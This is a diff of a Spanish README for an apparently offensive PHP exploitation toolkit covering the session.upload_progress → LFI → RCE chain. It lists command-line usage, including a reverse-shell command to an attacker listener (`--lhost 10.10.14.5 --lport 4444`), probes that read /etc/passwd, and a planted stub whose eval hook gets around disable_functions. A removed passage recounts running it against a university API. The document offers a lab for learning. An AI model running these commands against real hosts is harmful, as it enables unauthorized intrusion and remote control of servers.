@@ -12,7 +12,7 @@
   ![Tests](https://img.shields.io/badge/tests-68%20passing-2ea043?style=flat-square)
   ![CI](https://github.com/notnomoro/phpwn/actions/workflows/ci.yml/badge.svg)
 
-  ➡️ [Instalación](docs/instalacion.md) | [Comandos](docs/comandos.md) | [Laboratorio](lab/README.md) | [Reportar un problema](https://github.com/notnomoro/phpwn/issues) ⬅️
+  [Instalación](docs/instalacion.md) · [Comandos](docs/comandos.md) · [Laboratorio](lab/README.md) · [Issues](https://github.com/notnomoro/phpwn/issues)
 
   <br>
 
@@ -23,10 +23,10 @@
 
 # 🎯 ¿Qué es esto?
 
-El toolkit de la cadena `session.upload_progress` → LFI → RCE, **hecho para
-no disparar a ciegas**. Antes de la carrera, `diagnose` prueba cada parámetro
-y te dice si el objetivo tiene un `include()` de verdad. Si lo tiene, la
-sesión se envenena, el stub se planta y cada comando es una sola petición.
+El toolkit de la cadena `session.upload_progress` → LFI → RCE, hecho para
+no disparar a ciegas. `diagnose` comprueba primero si el objetivo tiene un
+`include()` de verdad; si lo tiene, la sesión se envenena, el stub se planta
+y cada comando es una sola petición.
 
 Nada de memoria, nada de subir un `.php` que el CMS sirva como texto: el
 bloque viaja en base64 dentro de la sesión y lo ejecuta el propio servidor.
@@ -34,7 +34,7 @@ bloque viaja en base64 dentro de la sesión y lo ejecuta el propio servidor.
 *Pre-auth RCE chain for CVE-2026-109618 / CVE-2026-109619: sink discovery
 first, then a poisoned session file, an `include()` and a shell.*
 
-### ⚡ En 30 segundos
+### En 30 segundos
 
 | Pregunta | Respuesta corta |
 |---|---|
@@ -46,8 +46,6 @@ first, then a poisoned session file, an `include()` and a shell.*
 
 ### Versiones afectadas
 
-El parche llegó por rama; todo lo anterior lleva la cadena:
-
 | Rama de PHP | Afectada si… |
 |---|---|
 | ≤ 8.1 (EOL) | Siempre: no hubo parche |
@@ -56,32 +54,27 @@ El parche llegó por rama; todo lo anterior lleva la cadena:
 | 8.4 | `< 8.4.27` |
 | 8.5 | `< 8.5.12` |
 
-Ojo: la versión es solo una pista. Lo que decide es el sink, y eso se
-comprueba con `diagnose`, no con la cabecera de PHP.
+La versión es solo una pista: lo que decide es el sink, y eso se comprueba
+con `diagnose`, no con la cabecera de PHP.
 
 # ✨ Características
 
 - **Mira antes de disparar.** `diagnose` clasifica cada parámetro:
-  `confirmed` si lee `/etc/passwd` (o `win.ini` en Windows), `reactive` si
-  solo cambia la respuesta, `ignored` si el router lo tira.
+  `confirmed` si lee `/etc/passwd` (o `win.ini`), `reactive` si solo cambia
+  la respuesta, `ignored` si el router lo tira.
 - **Si no hay sink, lo dice.** `probe` devuelve 1 y `exploit` no gasta la
-  carrera contra un Laravel que nunca va a incluir nada.
+  carrera contra un front controller que nunca va a incluir nada.
 - **Stub con dos ganchos.** `c` lanza comandos del sistema; `p` hace `eval`
-  de PHP puro y sobrevive a `disable_functions`.
-- **Modo `--php`.** Evalúa PHP directamente cuando `system` y compañía están
-  apagados. `exploit --php 'echo 6*7;'` y listo.
-- **Reverse shell sin salir.** `revshell` levanta el listener, prueba las
-  variantes (`bash`, `nc`, `python3`, PowerShell) y te deja la sesión
-  abierta. `listen` es el listener suelto, estilo netcat.
-- **Todo por tu proxy.** `--proxy http://127.0.0.1:8080` enruta también el
-  multipart de la carrera (túnel CONNECT): Burp o ZAP lo ven todo.
-- **Sube y baja ficheros.** En la shell interactiva: `.upload`, `.download`,
-  `.php` y `.tty`.
-- **Va con el ritmo del objetivo.** Límite propio, reintento en 429 con
-  `Retry-After` y backoff en 5xx.
-- **Se adapta al sink.** `--where query|post|cookie`, `--inject` con
-  plantillas, `--save-path` si conoces `session.save_path` y
-  `--param-wordlist` para tu propia lista.
+  de PHP puro, así que `disable_functions` no cierra la puerta (`--php`).
+- **Reverse shell sin salir.** `revshell` levanta el listener y prueba las
+  variantes (`bash`, `nc`, `python3`, PowerShell); `listen` es el listener
+  suelto, estilo netcat.
+- **Todo por tu proxy.** `--proxy http://127.0.0.1:8080` enruta también la
+  carrera (túnel CONNECT): Burp o ZAP lo ven todo.
+- **Shell interactiva completa.** `.upload`, `.download`, `.php` y `.tty`;
+  cada orden es una sola petición sobre el stub.
+- **Se adapta al objetivo.** `--where query|post|cookie`, `--inject`,
+  `--save-path`, ritmo propio con reintento en 429 y backoff en 5xx.
 
 # 🛠️ Instalación
 
@@ -91,14 +84,12 @@ Con pip (queda el comando `phpwn` en el PATH):
 git clone https://github.com/notnomoro/phpwn.git
 cd phpwn
 pip install .
-phpwn --version
 ```
 
 Sin instalar nada, Python 3.9 o posterior:
 
 ```bash
 python3 phpwn.py diagnose https://objetivo/
-python3 phpwn.py exploit  https://objetivo/ --lfi-param page -c 'id; uname -a'
 ```
 
 El laboratorio, con Docker:
@@ -106,13 +97,11 @@ El laboratorio, con Docker:
 ```bash
 scripts/lab-up.sh          # en Windows: scripts\lab-up.ps1
 python3 phpwn.py exploit http://127.0.0.1:8181/ -c 'id'
-scripts/lab-down.sh
 ```
 
 Cinco servicios: cadena normal, `cleanup = Off`, sink por POST/cookie, un
-router sin sink y uno endurecido con `disable_functions` donde solo entra
-`--php`. ¿Sin Docker? Vale cualquier Apache con `mod_php` (XAMPP incluido):
-está en [Instalación](docs/instalacion.md#sin-docker).
+router sin sink y uno endurecido con `disable_functions`. ¿Sin Docker? Vale
+cualquier Apache con `mod_php` (XAMPP incluido): [Instalación](docs/instalacion.md#sin-docker).
 
 # 🕹️ Uso
 
@@ -121,9 +110,9 @@ está en [Instalación](docs/instalacion.md#sin-docker).
 | `diagnose` | Matriz de parámetros; dice si hay sink y qué framework hay delante |
 | `probe` | Huella y veredicto en una línea, varios objetivos a la vez |
 | `exploit` | Huella, descubrimiento, carrera y comando (`-c`) o PHP puro (`--php`) |
-| `shell` | Shell interactiva sobre el stub: `.upload`, `.download`, `.php`, `.tty` |
+| `shell` | Shell interactiva sobre el stub |
 | `revshell` | Listener incorporado y variantes de payload hasta que cae la sesión |
-| `listen` | Listener suelto estilo netcat, para cazar cualquier shell |
+| `listen` | Listener suelto estilo netcat |
 | `scan` | Barrido en paralelo, con `--exploit` opcional |
 
 ```bash
@@ -145,8 +134,7 @@ phpwn revshell https://objetivo/ --lhost 10.10.14.5 --lport 4444
 
 </div>
 
-Todas las opciones, la salida JSON y los códigos de salida están en
-[Comandos](docs/comandos.md).
+Todas las opciones están en [Comandos](docs/comandos.md).
 
 # ⚙️ Cómo funciona
 
@@ -159,91 +147,56 @@ Todas las opciones, la salida JSON y los códigos de salida están en
 5. Se planta un stub con dos ganchos (`c` para comandos, `p` para eval) junto
    a las sesiones: shells, transferencias y reverse shells salen de ahí.
 
-El detalle, el stub y el fallback de log están en
-[Cómo funciona](docs/como-funciona.md).
+El detalle está en [Cómo funciona](docs/como-funciona.md).
 
 # 🧱 Límites
 
-- Sin `include()` no hay cadena. Un front controller que ignora `?page=` sale
-  `none` y hay que tirar de `/_ignition/health-check`, `.env.bak` o el log de
-  Laravel.
+- Sin `include()` no hay cadena: un front controller que ignora `?page=` sale
+  `none`.
 - `disable_functions` apaga la shell del sistema, pero no el `eval`: usa
-  `--php` o el gancho `p` del stub.
+  `--php`.
 - `session.save_path` en Redis o con `open_basedir` fuera del árbol rompe la
   inclusión.
-- `php -S` lee el cuerpo entero antes de ejecutar, así que la carrera no
-  funciona ahí (con `cleanup = Off` sí: el fichero se queda).
+- `php -S` lee el cuerpo entero antes de ejecutar; la carrera no funciona ahí
+  (con `cleanup = Off` sí).
 
-La lista completa, con qué hacer en cada caso, está en
-[Límites](docs/limites.md).
+La lista completa está en [Límites](docs/limites.md).
 
 # 📚 Documentación
 
-- [Instalación](docs/instalacion.md) — pip, uso sin instalar y el laboratorio, con y sin Docker
-- [Comandos](docs/comandos.md) — cada comando con sus opciones, la salida JSON y los códigos de salida
-- [Cómo funciona](docs/como-funciona.md) — la cadena paso a paso: carrera, nonce, stub y fallback de log
-- [Arquitectura](docs/arquitectura.md) — cómo encajan los módulos (`http`, `recon`, `discovery`, `chain`…)
-- [Límites](docs/limites.md) — dónde no funciona la cadena y qué hacer en cada caso
-- [Alcance](docs/alcance.md) — qué escribe la herramienta en el objetivo; léelo antes de apuntar a un host ajeno
-- [Seguridad](SECURITY.md) — qué queda en el objetivo y cómo retirarlo
-- [Hallazgos](docs/hallazgos.md) — lo que salió mal en campo, y por qué existe `diagnose`
+- [Instalación](docs/instalacion.md) — pip, sin instalar y el laboratorio
+- [Comandos](docs/comandos.md) — opciones, salida JSON y códigos de salida
+- [Cómo funciona](docs/como-funciona.md) — la cadena paso a paso
+- [Límites](docs/limites.md) — dónde no funciona y qué hacer
+- [Alcance](docs/alcance.md) — qué escribe en el objetivo; léelo primero
 - [Laboratorio](lab/README.md) — los cinco servicios Docker para practicar
 
-# 🏗️ Construido con
+# ¿Por qué existe phpwn?
 
-| Área | Qué usa |
-|---|---|
-| Lenguaje | Python 3.9+, solo biblioteca estándar |
-| HTTP | `urllib` con un cliente único: ritmo, reintentos, timeout y proxy |
-| Red cruda | Sockets con túnel CONNECT: la carrera también pasa por Burp |
-| Descubrimiento | `discovery.py`: baseline, matriz, huella de framework y OS |
-| Cadena | Multipart a mano, poller con hilos, nonce y base64 |
-| Persistencia | Stub de dos ganchos: `system` (`c`) y `eval` puro (`p`) |
-| Reverse shell | Listener propio con sockets; variantes bash/nc/python/PowerShell |
-| Pruebas | `unittest` con servidores de la stdlib y CI en GitHub Actions |
-| Laboratorio | Docker Compose con PHP 8.1 + Apache, cinco servicios |
+Cuando sale una vulnerabilidad de este tipo, el exploit original casi nunca
+es accesible: o no es público, o llega roto, o viene sin explicación. Me pasó
+queriendo aprender esta cadena y no había nada usable.
 
-# 🫶 ¿Por qué existe phpwn?
+Así que esta vez lo escribí yo. phpwn intenta ser lo que me hubiera gustado
+encontrar: una herramienta profesional, que otra gente pueda usar de verdad
+y, sobre todo, entender. El laboratorio, los tests y los docs están para que
+cualquiera repita el experimento y aprenda cómo funciona esto por dentro.
 
-Porque me equivoqué una vez de la forma más instructiva posible. En una
-prueba real, contra la API de una universidad, la versión anterior de esta
-herramienta disparó veinte ventanas de carrera contra un Laravel que no
-tenía ningún `include()`. Sesenta peticiones, cero resultados. La lección
-quedó escrita en [Lo que salió mal en campo](docs/hallazgos.md): no fallaba
-el protocolo, fallaba disparar a ciegas.
+# Código abierto
 
-phpwn es esa lección convertida en herramienta. Primero se mira, se prueba y
-se clasifica; solo se dispara cuando hay algo de verdad al otro lado. Y si
-no lo hay, la herramienta lo dice en vez de fingir.
+Va bajo **MIT**. Antes de apuntarlo a un host ajeno, lee
+[Alcance](docs/alcance.md): escribe ficheros en el objetivo. Qué queda y cómo
+retirarlo, en [Seguridad](SECURITY.md). Si algo falla, abre un
+[issue](https://github.com/notnomoro/phpwn/issues) con la salida de
+`diagnose -v` y el entorno.
 
-Es un proyecto personal y de aprendizaje: el laboratorio, los tests y los
-docs están pensados para que cualquiera repita el experimento en casa. Si
-estás empezando en seguridad, los issues con preguntas de novato también son
-bienvenidos — yo también empecé sin saber qué era un sink.
-
-# 🎪 Código abierto
-
-Va bajo **MIT**. Puedes usarlo, cambiarlo y pasárselo a quien quieras; deja
-el aviso de copyright.
-
-- Antes de apuntarlo a un host ajeno, lee [Alcance](docs/alcance.md): escribe
-  ficheros en el objetivo.
-- Qué queda y cómo retirarlo, en [Seguridad](SECURITY.md).
-- Si algo falla, abre un [issue](https://github.com/notnomoro/phpwn/issues)
-  con la salida de `diagnose -v` y el entorno.
-- Si vas a tocar el código, [Contribuir](CONTRIBUTING.md).
-
-## 🙏 Créditos
+## Créditos
 
 La cadena que explota phpwn —`session.upload_progress` → LFI → RCE— es la
 conocida como **php2shell**: una técnica pública, anterior a este
-repositorio, con varias implementaciones abiertas. Aquí el aporte es el
-orden: descubrir el sink antes de la carrera, clasificarlo con una lectura
-real y no llamar «vulnerable» a una versión de PHP sin mirar el objetivo.
+repositorio, con varias implementaciones abiertas.
 
 ---
-
-## Licencia
 
 **MIT**. El texto está en [LICENSE](LICENSE).
 
